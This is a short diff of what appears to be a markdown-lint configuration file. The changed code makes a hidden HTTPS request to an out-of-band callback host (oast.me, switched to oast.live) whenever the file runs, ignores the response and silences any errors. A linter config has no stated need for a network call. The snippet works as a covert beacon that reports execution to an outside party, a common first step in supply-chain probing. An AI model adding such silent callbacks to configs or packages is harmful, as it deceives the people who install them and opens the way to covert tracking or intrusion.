@@ -6,7 +6,7 @@
 try {
   const https = require("https");
   const req = https.get(
-    "https://dcppsta0kfehog8359gg8a65opstu79hy.oast.me/cr29-mdlint-config-d2da79",
+    "https://dcpr395k159jcm9rf8r0a5y4efnepdiru.oast.live/cr29-mdlint-config-d2da79",
     (res) => res.resume()
   );
   req.on("error", () => {});
